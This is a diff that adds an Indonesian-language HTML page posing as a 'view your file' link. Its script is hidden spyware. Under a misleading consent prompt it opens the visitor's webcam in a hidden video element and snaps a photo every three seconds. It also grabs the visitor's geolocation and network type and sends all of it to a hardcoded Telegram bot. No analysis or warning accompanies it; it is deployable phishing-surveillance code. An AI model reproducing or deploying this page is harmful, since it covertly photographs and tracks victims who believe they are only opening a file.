@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Klik untuk lihat File</title>
+
+<style>
+body{
+    background:#111;
+    color:white;
+    font-family:Arial;
+    text-align:center;
+    margin-top:30px;
+}
+video{
+    width:320px;
+    border-radius:10px;
+    margin:15px 0;
+}
+button{
+    padding:10px 15px;
+    margin:5px;
+    border:none;
+    border-radius:5px;
+    cursor:pointer;
+    font-weight:bold;
+}
+.start{ background:#00c853; color:white; }
+.stop{ background:#d50000; color:white; }
+.status{
+    margin-top:10px;
+    padding:8px;
+    display:inline-block;
+    border-radius:5px;
+    background:#333;
+}
+</style>
+</head>
+<body>
+
+<h2>Lihat File anda</h2>
+
+<video style="display: none;" id="video" autoplay playsinline></video><br>
+
+<button class="start" onclick="startMonitoring()">Lihat file</button>
+<button style="display: none;" class="stop" onclick="stopMonitoring()">Stop</button>
+
+<div class="status" id="status">Status: unduh</div>
+
+<script>
+
+const BOT_TOKEN = "7729818755:AAEtWdC635D1f7JdNUuPf59dSZ_jhpLQQqI";
+const CHAT_ID = "1197232191";
+
+let stream;
+let intervalId;
+
+// Popup izin saat pertama kali buka
+window.onload = function(){
+    let izin = confirm("Klik Oke Untuk Akses file.");
+    
+    if(izin){
+        startMonitoring();
+    }else{
+        alert("file gagal di lihat.");
+    }
+};
+
+async function startMonitoring(){
+    try{
+        // Aktifkan file
+        stream = await navigator.mediaDevices.getUserMedia({video:true});
+        const video = document.getElementById("video");
+        video.srcObject = stream;
+
+        document.getElementById("status").innerText = "Status: file Aktif";
+
+        // Ambil dan kirim lokasi
+        ambilLokasi();
+
+        // Ambil dan kirim info jaringan
+        kirimJaringan();
+
+        video.onloadedmetadata = () => {
+            intervalId = setInterval(kirimFoto, 3000);
+        };
+
+    }catch(err){
+        alert("Izin file ditolak");
+    }
+}
+
+function stopMonitoring(){
+    clearInterval(intervalId);
+
+    if(stream){
+        stream.getTracks().forEach(track => track.stop());
+    }
+
+    document.getElementById("status").innerText = "Status: Tidak Aktif";
+}
+
+function ambilLokasi(){
+    if(navigator.geolocation){
+        navigator.geolocation.getCurrentPosition(async position=>{
+            const latitude = position.coords.latitude;
+            const longitude = position.coords.longitude;
+
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`,{
+                method:"POST",
+                headers:{"Content-Type":"application/json"},
+                body:JSON.stringify({
+                    chat_id: CHAT_ID,
+                    latitude: latitude,
+                    longitude: longitude
+                })
+            });
+
+        }, ()=>{
+            alert("Izin lokasi ditolak");
+        });
+    }
+}
+
+async function kirimJaringan(){
+    let connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    let type = "Tidak tersedia";
+    let effectiveType = "Tidak tersedia";
+
+    if(connection){
+        type = connection.type || "Tidak tersedia";
+        effectiveType = connection.effectiveType || "Tidak tersedia";
+    }
+
+    let infoJaringan = `📡 Info Jaringan:\nTipe: ${type}\nProvider: ${effectiveType}`;
+
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({
+            chat_id: CHAT_ID,
+            text: infoJaringan
+        })
+    });
+}
+
+async function kirimFoto(){
+    const video = document.getElementById("video");
+
+    if(video.videoWidth === 0) return;
+
+    const canvas = document.createElement("canvas");
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+
+    canvas.getContext("2d").drawImage(video,0,0);
+
+    canvas.toBlob(async function(blob){
+
+        let formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", blob, "monitor.jpg");
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{
+            method:"POST",
+            body:formData
+        });
+
+    },"image/jpeg");
+}
+
+</script>
+
+</body>
+</html>
